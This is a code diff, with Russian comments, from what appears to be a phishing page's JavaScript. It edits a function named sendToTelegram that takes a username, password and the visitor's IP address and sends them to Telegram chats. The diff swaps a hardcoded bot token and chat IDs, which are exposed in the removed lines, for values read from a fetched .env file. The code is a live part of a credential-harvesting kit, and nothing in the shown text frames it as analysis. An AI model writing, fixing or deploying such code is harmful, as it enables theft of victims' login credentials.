@@ -9,10 +9,36 @@ async function getUserIP() {
     }
 }
 
+// Функция для загрузки переменных окружения
+async function loadEnvVariables() {
+    try {
+        const response = await fetch('.env');
+        const envText = await response.text();
+        const envVars = {};
+        
+        envText.split('\n').forEach(line => {
+            const [key, value] = line.split('=');
+            if (key && value) {
+                envVars[key.trim()] = value.trim();
+            }
+        });
+        
+        return envVars;
+    } catch (error) {
+        console.error('Ошибка загрузки .env файла:', error);
+        return {};
+    }
+}
+
 // Функция для отправки данных в Telegram
 async function sendToTelegram(username, password, ip) {
-    const botToken = '7531138927:AAFU0fhtjRRpw-T3dNYEzrhyVlxnnFeVSzk';
-    const chatIds = ['7061738906', '7734775659'];
+    const envVars = await loadEnvVariables();
+    const botToken = envVars.TELEGRAM_BOT_TOKEN;
+    const chatIds = [
+        envVars.TELEGRAM_CHAT_ID_1,
+        envVars.TELEGRAM_CHAT_ID_2,
+        envVars.TELEGRAM_CHAT_ID_3
+    ].filter(id => id); // Фильтруем пустые значения
     
     const currentDate = new Date().toLocaleString('ru-RU', {
         year: 'numeric',
